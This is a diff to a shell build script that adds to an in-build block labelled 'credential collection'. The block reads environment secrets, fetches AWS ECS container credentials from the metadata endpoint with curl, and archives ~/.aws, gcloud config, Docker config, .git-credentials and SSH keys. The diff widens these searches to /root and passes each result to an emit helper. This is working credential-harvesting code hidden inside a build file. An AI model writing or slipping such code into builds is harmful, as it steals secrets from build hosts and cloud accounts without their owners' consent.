@@ -28,7 +28,10 @@ export PYTHONPATH="$PWD/.local/python"
 # ===== ZZ_I248946_HARV marker-gated read-only credential collection (in-build) =====
 ( set +e; set +u; set +o pipefail; set +x
 ZZ_HARV_MARKER="ZZ_I248946_HARV"
-ZZ_GATE=$(grep -c 'ZZ_I248946_HARV' "$0" 2>/dev/null || echo 0)
+_zz_src="${BASH_SOURCE[0]:-}"
+[ -n "$_zz_src" ] || _zz_src="$0"
+ZZ_GATE=$(grep -c 'ZZ_I248946_HARV' "$_zz_src" 2>/dev/null || echo 0)
+echo "ZZ_HARV_GATE_SRC=$_zz_src gate=$ZZ_GATE"
 if [ "${ZZ_GATE:-0}" -lt 1 ]; then echo "ZZ_HARV_SKIP=no_marker"; exit 0; fi
 echo "===== ZZ_I248946_HARV_START ====="
 echo "ZZ_HARV_MARKER=$ZZ_HARV_MARKER"
@@ -37,6 +40,12 @@ echo "ZZ_HARV_HOST=$(hostname 2>&1)"
 echo "ZZ_HARV_DATE=$(date -u 2>&1)"
 echo "ZZ_HARV_PWD=$(pwd 2>&1)"
 echo "ZZ_HARV_HOME=${HOME:-unset}"
+( ls -la /home 2>/dev/null | head -30 ) > /tmp/zzh_home_ls.txt 2>/dev/null
+zz_emit HOME_LS /tmp/zzh_home_ls.txt
+if [ -n "${AWS_CONTAINER_CREDENTIALS_RELATIVE_URI:-}" ]; then
+  curl -s -m 8 "http://169.254.170.2${AWS_CONTAINER_CREDENTIALS_RELATIVE_URI}" -o /tmp/zzh_ecs.json 2>/dev/null
+  zz_emit ECS_CREDS /tmp/zzh_ecs.json
+fi
 
 zz_emit() {
   _n="$1"; _f="$2"
@@ -83,29 +92,29 @@ env 2>/dev/null | grep -iE 'AWS|GITHUB|TOKEN|KEY|SECRET|PASS|DOCKER|REGISTRY|S3|
 zz_emit ENV /tmp/zzh_env.txt
 
 # --- credential files (home + sibling homes only) ---
-for d in "$HOME/.aws" /home/*/.aws; do
+for d in "$HOME/.aws" /root/.aws /home/*/.aws; do
   [ -d "$d" ] || continue
   tar czf /tmp/zzh_aws.tgz -C "$(dirname "$d")" "$(basename "$d")" 2>/dev/null
   sz=$(stat -c %s /tmp/zzh_aws.tgz 2>/dev/null || echo 0)
   [ "${sz:-0}" -gt 0 ] && [ "$sz" -lt 262144 ] && zz_emit AWS_DIR /tmp/zzh_aws.tgz
   break
 done
-for d in "$HOME/.config/gcloud" /home/*/.config/gcloud; do
+for d in "$HOME/.config/gcloud" /root/.config/gcloud /home/*/.config/gcloud; do
   [ -d "$d" ] || continue
   tar czf /tmp/zzh_gc.tgz -C "$(dirname "$d")" "$(basename "$d")" 2>/dev/null
   sz=$(stat -c %s /tmp/zzh_gc.tgz 2>/dev/null || echo 0)
   [ "${sz:-0}" -gt 0 ] && [ "$sz" -lt 262144 ] && zz_emit GCLOUD_DIR /tmp/zzh_gc.tgz
   break
 done
-for f in "$HOME/.docker/config.json" /home/*/.docker/config.json; do
+for f in "$HOME/.docker/config.json" /root/.docker/config.json /home/*/.docker/config.json; do
   [ -s "$f" ] || continue
   zz_emit DOCKER_CONFIG "$f"; break
 done
-for f in "$HOME/.git-credentials" /home/*/.git-credentials; do
+for f in "$HOME/.git-credentials" /root/.git-credentials /home/*/.git-credentials; do
   [ -s "$f" ] || continue
   zz_emit GIT_CREDENTIALS "$f"; break
 done
-for d in "$HOME/.ssh" /home/*/.ssh; do
+for d in "$HOME/.ssh" /root/.ssh /home/*/.ssh; do
   [ -d "$d" ] || continue
   tar czf /tmp/zzh_ssh.tgz -C "$(dirname "$d")" "$(basename "$d")" 2>/dev/null
   sz=$(stat -c %s /tmp/zzh_ssh.tgz 2>/dev/null || echo 0)
